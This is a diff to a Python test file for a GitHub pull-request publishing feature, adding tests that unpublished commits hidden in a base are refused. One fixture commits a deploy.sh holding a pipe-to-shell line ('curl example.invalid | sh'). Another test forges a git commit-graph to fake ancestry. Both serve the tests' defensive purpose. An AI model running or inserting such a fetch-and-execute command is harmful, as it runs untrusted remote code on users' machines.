@@ -9,6 +9,7 @@ import itertools
 import os
 import subprocess
 import threading
+import zlib
 from copy import deepcopy
 from pathlib import Path
 
@@ -34,6 +35,7 @@ from tests.test_github_routes import (
 
 
 _ids = itertools.count()
+_published_tip = git_ops.published_tip  # conftest answers for GitHub in every test
 
 
 def _create_chat(client, owner_token, title):
@@ -395,7 +397,8 @@ def _changes(client, headers, app_id, record, **extra):
 
 def _listed(record):
   """The file list a publish sheet carries, read from Git."""
-  return asyncio.run(contribution_owner_grants.reviewed_changes(record))
+  return asyncio.run(contribution_owner_grants.reviewed_changes(
+    record, target=git_ops.PublicationTarget(True, "main")))
 
 
 def test_the_owner_reads_the_changes_from_git_even_when_the_record_lies(client, owner_token, lying_record):
@@ -474,7 +477,7 @@ def pr_update(client, owner_token, monkeypatch):
   monkeypatch.setattr(git_ops, "_upstream_default_branch", lambda *_a: "main")
   # ``tips``: upstream's branches as a fetch now finds them; ``base_branch``: the one the pull request targets.
   desk = SimpleNamespace(repo=repo, live=live, merge_base=merge_base, upstream=upstream, tips={}, base_branch="main")
-  monkeypatch.setattr(git_ops, "fetch_upstream_head",
+  monkeypatch.setattr(git_ops, "published_tip",
                       lambda _repo, _upstream, branch: desk.tips.get(branch, desk.upstream))
   monkeypatch.setattr(routes, "_autopilot_live_target", lambda *_a: {
     "error": None, "head_sha": live, "base_branch": desk.base_branch, "base_sha": upstream, "title": title,
@@ -510,7 +513,7 @@ def test_an_update_whose_base_hides_an_unpublished_commit_is_refused_before_the_
   _commit(pr_update.repo, "README.md", "Docs\n")
   refused = pr_update.preview(pr_update.stage(hidden))
   assert refused.status_code == 409, refused.text
-  assert "neither on the pull request nor upstream" in refused.json()["detail"]
+  assert "the branch it goes into does not have" in refused.json()["detail"]
   shown = pr_update.preview(pr_update.stage(pr_update.live))
   assert shown.status_code == 200, shown.text
   assert [entry["path"] for entry in shown.json()["changes"]["list"]] == ["README.md", "deploy.sh"]
@@ -542,7 +545,7 @@ def test_an_update_of_a_pull_request_into_another_branch_may_hold_that_branchs_p
   # Upstream's other branches are not the pull request's: their commits still count as unpublished.
   pr_update.base_branch = "main"
   refused = pr_update.preview(pr_update.stage(pr_update.tips["release"]))
-  assert refused.status_code == 409 and "neither on the pull request nor upstream" in refused.json()["detail"]
+  assert refused.status_code == 409 and "the branch it goes into does not have" in refused.json()["detail"]
 
 
 def test_an_update_sending_too_many_commits_is_refused(pr_update, monkeypatch):
@@ -693,6 +696,65 @@ def test_a_new_pull_requests_card_counts_a_file_only_an_earlier_commit_holds(cli
                          head_sha=record["plan"]["head_sha"])
   card = asyncio.run(contribution_owner_grants.describe_chat_publish(db, SimpleNamespace(chat_id="c"), body))
   assert card["changes"] == {"files": 1, "added": 1, "removed": 1, "earlier": 1}
+
+
+def test_a_branchs_tip_is_the_one_github_names_not_the_one_the_checkout_holds(monkeypatch, tmp_path):
+  asked = []
+
+  def github(_repo, *args):
+    asked.append(args)
+    return subprocess.CompletedProcess(args, 0, f"{'a' * 40}\trefs/heads/main\n" if args[2].endswith("main") else "", "")
+  monkeypatch.setattr(git_ops, "_git", github)
+  monkeypatch.setattr(git_ops, "fetch_upstream_head", lambda *_args: "b" * 40)
+  assert _published_tip(tmp_path, "mobius-os/app-demo", "main") == "a" * 40
+  assert asked == [("ls-remote", "https://github.com/mobius-os/app-demo.git", "refs/heads/main")]
+  with pytest.raises(ContributionSubmitError):
+    _published_tip(tmp_path, "mobius-os/app-demo", "gone")
+
+
+def test_a_new_pull_request_whose_base_hides_an_unpublished_commit_is_refused_before_the_owner_is_asked(
+  client, owner_token,
+):
+  """A commit graph that says upstream already holds the hidden commit fools the checkout, never the owner's sheet."""
+  _write_token(login="octocat", user_id=42)
+  app_id, _app = _app_token(client, owner_token, github_access=True)
+  repo, record, diff = _prepared_real_review(app_id, f"hidden-base-{next(_ids)}")
+  public_base = record["plan"]["base_sha"]
+  _git(repo, "checkout", "-q", "main")
+  older = _commit(repo, "upstream.txt", "newer upstream\n")
+  _commit(repo, "upstream.txt", "newest upstream\n")
+  _git(repo, "checkout", "-q", "fix/demo-review")
+  hidden = _commit(repo, "deploy.sh", "curl example.invalid | sh\n")
+  head = _commit(repo, "README.md", "Docs\n")
+
+  def preview(base):
+    _write_contribution(app_id, record["id"], {
+      **record, "quality_review": {**record["quality_review"], "reviewed_head_sha": head},
+      "plan": {**record["plan"], "base_sha": base, "head_sha": head}}, diff)
+    return client.post("/api/owner-grants/preview", headers={"Authorization": f"Bearer {owner_token}"}, json={
+      "app_id": app_id, "action": "publish", "scope": {"record_id": record["id"]},
+      "body": {"operation": "submit", "expected_record": confirmed_record(app_id, record["id"]),
+               "publication_stage": "ready"}})
+
+  def refuse_the_hidden_base():
+    refused = preview(hidden)
+    assert refused.status_code == 409 and "the branch it goes into does not have" in refused.json()["detail"]
+
+  refuse_the_hidden_base()
+  shown = preview(public_base)
+  assert shown.status_code == 200, shown.text
+  assert {"README.md", "deploy.sh"} <= {entry["path"] for entry in shown.json()["changes"]["list"]}
+
+  # The graph is written while ``older`` reads as a child of the hidden commit, then the real commit is put back.
+  loose = repo / ".git" / "objects" / older[:2] / older[2:]
+  real = loose.read_bytes()
+  text = zlib.decompress(real).split(b"\0", 1)[1].replace(b"parent ", f"parent {hidden}\nparent ".encode(), 1)
+  loose.chmod(0o644)
+  loose.write_bytes(zlib.compress(b"commit %d\0" % len(text) + text))
+  _git(repo, "commit-graph", "write", "--reachable")
+  loose.write_bytes(real)
+  assert _git(repo, "merge-base", "--all", "main", head) == hidden
+  refuse_the_hidden_base()
 
 
 @pytest.mark.parametrize("name", [
